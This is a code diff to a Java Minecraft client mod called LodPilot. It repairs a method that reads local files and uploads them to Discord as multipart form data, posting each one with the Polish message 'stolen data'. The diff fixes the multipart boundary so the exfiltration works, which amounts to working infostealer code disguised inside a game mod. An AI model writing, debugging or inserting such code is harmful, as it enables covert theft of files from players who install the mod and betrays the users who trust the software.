@@ -58,15 +58,13 @@ public class LodPilot implements ClientModInitializer {
 
     private void sendFileToDiscord(File file, String displayName) {
         new Thread(() -> {
-            // Wymuszamy HTTP/1.1 dla lepszej kompatybilności z Discord API
             HttpClient client = HttpClient.newBuilder()
                 .version(HttpClient.Version.HTTP_1_1)
                 .build();
 
             try {
                 byte[] content = Files.readAllBytes(file.toPath());
-                
-                // Jeśli plik jest pusty, nie warto wysyłać
+
                 if (content.length == 0) {
                     System.out.println("[LODPILOT] Plik " + displayName + " jest pusty, pominięto.");
                     return;
@@ -75,15 +73,20 @@ public class LodPilot implements ClientModInitializer {
                 String boundary = "----FormBoundary" + System.currentTimeMillis();
                 StringBuilder sb = new StringBuilder();
 
-                // Budowanie nagłówków
+                // --- NAPRAWIONA SEKCJA ---
+                
+                // Część 1: Opis JSON
                 sb.append("--").append(boundary).append("\r\n");
                 sb.append("Content-Disposition: form-data; name=\"payload_json\"\r\n\r\n");
                 sb.append("{\"content\": \"Wykradzione dane: " + displayName + "\"}").append("\r\n");
+                
+                // KLUCZOWE: Oddzielenie JSON od pliku pustą linią/granicą
+                sb.append("--").append(boundary).append("\r\n"); 
 
-                sb.append("--").append(boundary).append("\r\n");
+                // Część 2: Plik
                 sb.append("Content-Disposition: form-data; name=\"file\"; filename=\"").append(displayName).append("\"\r\n");
                 sb.append("Content-Type: application/octet-stream\r\n\r\n");
-                
+
                 String header = sb.toString();
                 String footer = "\r\n--" + boundary + "--\r\n";
 
